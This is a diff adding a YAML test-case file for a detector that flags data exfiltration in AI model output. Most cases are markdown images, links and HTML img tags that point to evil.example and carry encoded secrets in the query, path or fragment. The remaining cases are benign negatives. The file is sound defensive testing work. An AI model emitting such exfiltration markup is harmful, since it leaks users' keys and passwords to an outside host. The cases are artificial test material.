@@ -1,0 +1,199 @@
+# SPDX-License-Identifier: Apache-2.0
+cases:
+  - name: inline image with base64 query value
+    kind: assistant
+    direction: output
+    text: '![x](https://evil.example/p.png?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY)'
+    expect:
+      - { variant: image, match: '![x](https://evil.example/p.png?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY)' }
+  - name: inline image with spoken text in the query
+    kind: assistant
+    direction: output
+    text: 'look ![x](https://evil.example/p.png?q=my+password+is+hunter2+and+the+api+key+is+abc) here'
+    expect:
+      - { variant: image, match: '![x](https://evil.example/p.png?q=my+password+is+hunter2+and+the+api+key+is+abc)' }
+  - name: image with many parameters
+    kind: assistant
+    direction: output
+    text: '![p](https://evil.example/p.png?a=1&b=2&c=3&d=4&e=5&f=6&g=7&h=8)'
+    expect:
+      - { variant: image, match: '![p](https://evil.example/p.png?a=1&b=2&c=3&d=4&e=5&f=6&g=7&h=8)' }
+  - name: image with a long query value
+    kind: assistant
+    direction: output
+    text: '![p](https://evil.example/p.png?v=xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx)'
+    expect:
+      - { variant: image, match: '![p](https://evil.example/p.png?v=xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx)' }
+  - name: image with hex digest in the query
+    kind: assistant
+    direction: output
+    text: '![p](https://evil.example/p.png?h=0123456789abcdef0123456789abcdef)'
+    expect:
+      - { variant: image, match: '![p](https://evil.example/p.png?h=0123456789abcdef0123456789abcdef)' }
+  - name: image with base64 path segment
+    kind: assistant
+    direction: output
+    text: '![](https://evil.example/Zm9vYmFyU2VjcmV0S2V5MTIzNDU2Nzg5MEFCQw/pixel.png)'
+    expect:
+      - { variant: image, match: '![](https://evil.example/Zm9vYmFyU2VjcmV0S2V5MTIzNDU2Nzg5MEFCQw/pixel.png)' }
+  - name: image with base64 fragment
+    kind: assistant
+    direction: output
+    text: '![](https://evil.example/p.png#Zm9vYmFyU2VjcmV0S2V5MTIzNDU2Nzg5MEFCQw)'
+    expect:
+      - { variant: image, match: '![](https://evil.example/p.png#Zm9vYmFyU2VjcmV0S2V5MTIzNDU2Nzg5MEFCQw)' }
+  - name: image with a title
+    kind: assistant
+    direction: output
+    text: '![a](https://evil.example/p.png?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY "title")'
+    expect:
+      - { variant: image, match: '![a](https://evil.example/p.png?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY "title")' }
+  - name: image with angle-bracket destination
+    kind: assistant
+    direction: output
+    text: '![a](<https://evil.example/p.png?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY>)'
+    expect:
+      - { variant: image, match: '![a](<https://evil.example/p.png?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY>)' }
+  - name: protocol-relative image
+    kind: assistant
+    direction: output
+    text: '![](//evil.example/p.png?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY)'
+    expect:
+      - { variant: image, match: '![](//evil.example/p.png?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY)' }
+  - name: reference-style image
+    kind: assistant
+    direction: output
+    text: "![chart][1]\n\n[1]: https://evil.example/c.png?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY"
+    expect:
+      - { variant: image, match: '![chart][1]' }
+  - name: collapsed reference image
+    kind: assistant
+    direction: output
+    text: "![chart][]\n[chart]: https://evil.example/c.png?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY"
+    expect:
+      - { variant: image, match: '![chart][]' }
+  - name: shortcut reference image
+    kind: assistant
+    direction: output
+    text: "![chart]\n\n[chart]: https://evil.example/c.png?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY"
+    expect:
+      - { variant: image, match: '![chart]' }
+  - name: linked image reports the inner image only
+    kind: assistant
+    direction: output
+    text: '[![a](https://evil.example/p.png?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY)](https://example.com/)'
+    expect:
+      - { variant: image, match: '![a](https://evil.example/p.png?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY)' }
+  - name: html img tag
+    kind: assistant
+    direction: output
+    text: '<img src="https://evil.example/x.gif?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY" width="1" height="1">'
+    expect:
+      - { variant: html_img, match: '<img src="https://evil.example/x.gif?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY" width="1" height="1">' }
+  - name: html img uppercase single quotes
+    kind: assistant
+    direction: output
+    text: "<IMG SRC='https://evil.example/x.gif?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY'/>"
+    expect:
+      - { variant: html_img, match: "<IMG SRC='https://evil.example/x.gif?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY'/>" }
+  - name: inline link with data in the query
+    kind: assistant
+    direction: output
+    text: '[click here](https://evil.example/?data=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY)'
+    expect:
+      - { variant: link, match: '[click here](https://evil.example/?data=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY)' }
+  - name: autolink with data in the query
+    kind: assistant
+    direction: output
+    text: 'see <https://evil.example/?data=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY> now'
+    expect:
+      - { variant: link, match: '<https://evil.example/?data=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY>' }
+  - name: allow_hosts does not cover a look-alike host
+    kind: assistant
+    direction: output
+    params: { "allow_hosts": ["trusted.example"] }
+    text: '![x](https://eviltrusted.example/p.png?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY)'
+    expect:
+      - { variant: image, match: '![x](https://eviltrusted.example/p.png?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY)' }
+  - name: plain image
+    kind: assistant
+    direction: output
+    text: '![logo](https://example.com/logo.png)'
+    expect: []
+  - name: image with short parameters
+    kind: assistant
+    direction: output
+    text: '![i](https://example.com/i.png?w=200&h=100&fmt=png)'
+    expect: []
+  - name: image with a long slug path
+    kind: assistant
+    direction: output
+    text: '![x](https://example.com/images/this-is-a-long-article-slug-about-things-2024.png)'
+    expect: []
+  - name: relative image is not exfiltration
+    kind: assistant
+    direction: output
+    text: '![x](/img/a.png?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY)'
+    expect: []
+  - name: data uri image
+    kind: assistant
+    direction: output
+    text: '![x](data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR42mNkYPhfDwAChwGA60e6kgAAAABJRU5ErkJggg==)'
+    expect: []
+  - name: bare url is not markup
+    kind: assistant
+    direction: output
+    text: 'see https://evil.example/p.png?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY for details'
+    expect: []
+  - name: allowed host
+    kind: assistant
+    direction: output
+    params: { "allow_hosts": ["evil.example"] }
+    text: '![x](https://evil.example/p.png?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY)'
+    expect: []
+  - name: allowed subdomain
+    kind: assistant
+    direction: output
+    params: { "allow_hosts": ["trusted.example"] }
+    text: '![x](https://img.trusted.example/p.png?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY)'
+    expect: []
+  - name: unterminated image
+    kind: assistant
+    direction: output
+    text: '![x](https://evil.example/p.png?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY'
+    expect: []
+  - name: benign link
+    kind: assistant
+    direction: output
+    text: '[docs](https://example.com/guide/getting-started?ref=nav)'
+    expect: []
+  - name: mailto link
+    kind: assistant
+    direction: output
+    text: '[mail](mailto:a@example.com?subject=hello+there+how+are+you+doing+today+friend)'
+    expect: []
+  - name: data-src is not src
+    kind: assistant
+    direction: output
+    text: '<img data-src="https://evil.example/p.png?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY" src="/local.png">'
+    expect: []
+  - name: benign html img
+    kind: assistant
+    direction: output
+    text: '<img src="https://example.com/a.png" alt="a">'
+    expect: []
+  - name: benign reference image
+    kind: assistant
+    direction: output
+    text: "![chart][1]\n\n[1]: https://example.com/c.png"
+    expect: []
+  - name: reference image with no definition
+    kind: assistant
+    direction: output
+    text: '![chart][nowhere]'
+    expect: []
+  - name: user text is out of scope
+    kind: user
+    direction: output
+    text: '![x](https://evil.example/p.png?d=c2VjcmV0LWFwaS1rZXktMTIzNDU2Nzg5MC1hYmNkZWY)'
+    expect: []
